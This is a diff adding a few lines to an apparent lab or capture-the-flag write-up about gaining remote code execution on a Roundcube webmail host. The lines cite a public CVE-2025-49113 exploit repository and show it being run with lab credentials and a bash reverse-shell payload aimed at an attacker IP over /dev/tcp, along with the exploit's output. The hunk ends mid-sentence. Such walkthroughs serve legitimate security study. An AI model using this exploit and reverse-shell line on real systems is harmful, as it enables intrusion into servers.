@@ -135,7 +135,19 @@ Now i can work on getting RCE
 
 I first of all start a listener on my machine
 
+https://github.com/hakaioffsec/CVE-2025-49113-exploit
 
+```python
+❯❯❯ php CVE-2025-49113.php http://aftermath.hsm/roundcube/ maria 1qaz2wsx "bash -c 'exec bash -i &>/dev/tcp/10.200.148.120/443 <&1'"
+[+] Starting exploit (CVE-2025-49113)...
+[*] Checking Roundcube version...
+[*] Detected Roundcube version: 10509
+[+] Target is vulnerable!
+[+] Login successful!
+[*] Exploiting...
+```
+
+Ill run a reverse sh
 
 
 
